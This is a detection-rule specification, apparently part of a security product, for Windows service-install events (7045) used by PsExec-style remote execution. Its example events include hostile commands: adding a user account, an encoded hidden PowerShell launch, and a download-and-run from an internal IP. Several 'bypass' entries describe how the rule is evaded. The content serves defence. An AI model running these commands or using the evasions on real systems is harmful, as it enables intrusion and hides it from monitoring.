@@ -1,0 +1,225 @@
+# Behaviour spec: a service installed on a host to run a command or a dropped program, the way remote-execution
+# tools move in over SMB. rasd certify proves the rule fires on every event of each variant, or prints one that
+# slips past (docs/CERTIFY.md). Patterns are Python regular expressions matched in full; {i:text} is text with
+# each ASCII letter in either case.
+behaviour: >-
+  The Service Control Manager records a new service (System event 7045) installed to run a command on the
+  host or to start a program that was dropped there: the service's command is the command interpreter or
+  PowerShell, or its program is a remote-execution tool's own service component in the Windows folder, or it
+  sits in a folder any user can write or is started over the ADMIN$ share.
+
+sources:
+  - id: attack-service-execution
+    title: MITRE ATT&CK T1569.002, Service Execution (commands and payloads run through the service control manager; PsExec and sc.exe take a remote server)
+    url: https://attack.mitre.org/techniques/T1569/002/
+  - id: cmd
+    title: Microsoft Learn, cmd (/c carries out the command and exits)
+    url: https://learn.microsoft.com/windows-server/administration/windows-commands/cmd
+  - id: psexec
+    title: Microsoft Learn, Sysinternals PsExec (-r gives the name of the remote service to create)
+    url: https://learn.microsoft.com/sysinternals/downloads/psexec
+  - id: otrf-defender-driver
+    title: OTRF Security Datasets, empire_schtasks_creation_execution_elevated_user (a host's record of Defender installing its MpKslDrv driver from its Definition Updates folder)
+    url: https://github.com/OTRF/Security-Datasets
+  - id: impacket-psexec
+    title: Impacket, examples/psexec.py (-service-name and -remote-binary-name; a random service name and a random eight-letter executable when they are not given, uploaded through ADMIN$)
+    url: https://github.com/fortra/impacket/blob/master/examples/psexec.py
+  - id: short-names
+    title: Microsoft Learn, Naming Files, Paths, and Namespaces - Short vs. Long Names (a long name also has an 8.3 alias with a tilde and a digit, and either opens the file)
+    url: https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file
+
+define:
+  any: '[\s\S]*'
+  sep: '[\\/]'
+  scm: 'Service Control Manager'
+  windir: '(?:%{i:SystemRoot}%|[A-Za-z]:\\{i:Windows})'
+  name: '[A-Za-z0-9_$-]+'
+
+variants:
+  - name: The command interpreter as the service's command
+    why: >-
+      A service whose command is cmd or %COMSPEC% runs whatever follows /c as SYSTEM and needs no file on the
+      host [cmd]; it is how a command is run through the service control manager with nothing dropped
+      [attack-service-execution].
+    sources: [cmd, attack-service-execution]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ImagePath: '(?:"?(?:[A-Za-z]:\\{i:Windows}\\{i:System32}\\)?{i:cmd}(?:{i:.exe})?"?|%{i:COMSPEC}%)(?:\s{any})?'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: BTOBTO
+        ImagePath: '%COMSPEC% /Q /c echo cd ^> \\127.0.0.1\C$\__output 2^>^&1 > %TEMP%\execute.bat & %COMSPEC% /Q /c %TEMP%\execute.bat & del %TEMP%\execute.bat'
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: NetSvc
+        ImagePath: '"C:\Windows\System32\cmd.exe" /Q /c net user support /add'
+
+  - name: PowerShell as the service's command
+    why: >-
+      The service's command is Windows PowerShell or PowerShell 7 with its script on the command line, which
+      again leaves no file on the host [attack-service-execution].
+    sources: [attack-service-execution]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ImagePath: '"?(?:[A-Za-z]:\\[^"]*\\)?(?:{i:powershell}|{i:pwsh})(?:{i:.exe})?"?(?:\s{any})?'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: a1b2c3d
+        ImagePath: 'powershell.exe -nop -w hidden -noni -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA='
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: UpdSvc
+        ImagePath: '"C:\Program Files\PowerShell\7\pwsh.exe" -nop -c "iex (iwr http://10.0.0.5/s)"'
+
+  - name: A remote-execution tool under its own service name
+    why: >-
+      PsExec installs its service component as PSEXESVC unless it is told another name [psexec]; PAExec, RemCom
+      and CSExec, which work the same way, install theirs under names that start with PAExec, RemComSvc and
+      csexecsvc. Each drops the component into the Windows folder through ADMIN$.
+    sources: [psexec]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ServiceName: '(?:{i:PSEXESVC}|{i:PAExec}|{i:RemComSvc}|{i:csexecsvc}){any}'
+      ImagePath: '{windir}\\[^\\]+\.{i:exe}'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: PSEXESVC
+        ImagePath: '%SystemRoot%\PSEXESVC.exe'
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: PAExec-4120-WS07
+        ImagePath: '%SystemRoot%\PAExec-4120-WS07.exe'
+
+  - name: Impacket psexec with the names it makes up
+    why: >-
+      Impacket's psexec uploads its service component through ADMIN$ under eight random letters and installs it
+      under a random service name when it is given neither [impacket-psexec].
+    sources: [impacket-psexec]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ServiceName: '[A-Za-z]{4}'
+      ImagePath: '{windir}\\[A-Za-z]{8}\.{i:exe}'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: kHdT
+        ImagePath: '%systemroot%\aBcDeFgH.exe'
+
+  - name: A program in a folder any user can write, or started over ADMIN$
+    why: >-
+      The service starts an executable from a temporary folder, a user's AppData or Downloads, ProgramData or
+      the Public profile, or names it by its path on an ADMIN$ share; no product installs its service there.
+    sources: [attack-service-execution]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ImagePath: '"?(?:[A-Za-z]:\\(?:[^"]*\\)?(?:{i:AppData}|{i:ProgramData}|{i:Users}\\{i:Public}|{i:Temp}|{i:Downloads})\\[^"]*|\\\\[^\\"]+\\{i:ADMIN}\$\\[^"]*)\.{i:exe}"?'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: WinDefendHelper
+        ImagePath: 'C:\Users\Public\svchelper.exe'
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: a3f9c2e
+        ImagePath: '\\SRV-FS01\ADMIN$\a3f9c2e.exe'
+
+  - name: A remote-execution tool told which names to use
+    expect: bypass
+    why: >-
+      PsExec creates its service under the name given with -r [psexec], and Impacket's psexec takes the service
+      name and the name of the uploaded executable as options [impacket-psexec]. The component still lands in
+      the Windows folder through ADMIN$; only its names are the caller's. Three services installed that way on
+      a lab host were read by the shadow and not by the rule (purple/evasion_board/azure-20261210-service).
+    reason: The rule knows these tools by their default service names, and Impacket's executable by its eight random letters.
+    fix: >-
+      Read any executable a new service starts directly from the Windows folder, whatever its name; the
+      system's own services live in System32 and products install theirs under Program Files.
+    sources: [psexec, impacket-psexec]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ServiceName: '{name}'
+      ImagePath: '{windir}\\{name}\.{i:exe}'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: WinSystemHelper
+        ImagePath: '%SystemRoot%\WinSystemHelper.exe'
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: HTSvc
+        ImagePath: '%systemroot%\spoolhelper.exe'
+
+  - name: A program copied into System32 and installed under a name of the caller's
+    expect: bypass
+    why: >-
+      sc.exe takes a remote server and any path as the new service's program [attack-service-execution], and an
+      administrator of the target can first copy that program anywhere on it over an administrative share.
+      Placed in System32, it sits where the system's own services are.
+    reason: Nothing in the record sets it apart from a service of Windows itself; the name and the file are the caller's.
+    fix: >-
+      No pattern over one 7045 record closes it. A first-seen service name or program per host does, and so
+      does the file's creation in System32 over the network (Sysmon event 11 by the System process).
+    sources: [attack-service-execution]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ServiceName: '{name}'
+      ImagePath: '{windir}\\{i:System32}\\{name}\.{i:exe}'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: WinTelemetrySvc
+        ImagePath: 'C:\Windows\System32\wintelsvc.exe'
+
+  - name: ProgramData by its 8.3 short name
+    expect: bypass
+    why: >-
+      A folder with a long name also answers to an 8.3 alias [short-names]: ProgramData is PROGRA~ and a digit
+      the volume gave it, and a service whose command is a path through the alias starts the same program.
+    reason: The rule reads the folders any user can write by their long names.
+    fix: >-
+      Program Files answers to the same letters with another digit, so the text cannot tell a folder users
+      write from one they cannot. Read any alias in a new service's command: a person and a current installer
+      write long names, an old installer that writes Program Files short is the price, and a shadow carries
+      it.
+    sources: [short-names]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ServiceName: '{name}'
+      ImagePath: '"?[A-Za-z]:{sep}{i:PROGRA~}[0-9]{sep}{name}{sep}{name}\.{i:exe}"?'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: UpdSvc
+        ImagePath: 'C:\PROGRA~3\upd\svc.exe'
+
+  - name: Defender's own kernel driver
+    expect: quiet
+    why: >-
+      Defender installs its kernel drivers as services from its Definition Updates and Platform folders under
+      ProgramData, which only Defender and SYSTEM can write [otrf-defender-driver].
+    reason: >-
+      filter_defender_driver leaves out a .sys file two folders below either of them, each part a plain name with
+      no blank, quote or slash, so a command line cannot be written to fit it. One that fitted the filter as it
+      stood (it started under the Platform folder, climbed out with forward slashes and ended in .sys) was
+      started by Windows on a lab host and ran cmd.exe (purple/evasion_board/azure-20261210-service).
+    sources: [otrf-defender-driver]
+    event:
+      EventID: '7045'
+      Provider_Name: '{scm}'
+      ImagePath: '[A-Za-z]:\\{i:ProgramData}\\{i:Microsoft}\\{i:Windows Defender}\\(?:{i:Definition Updates}|{i:Platform})\\[^\\/\s"]+\\[^\\/\s"]+\.{i:sys}'
+    examples:
+      - EventID: 7045
+        Provider_Name: Service Control Manager
+        ServiceName: MpKslDrv
+        ImagePath: 'C:\ProgramData\Microsoft\Windows Defender\Definition Updates\{5EF0F2BC-0F3F-4D0B-9B38-07A5B4D1B5E7}\MpKslDrv.sys'
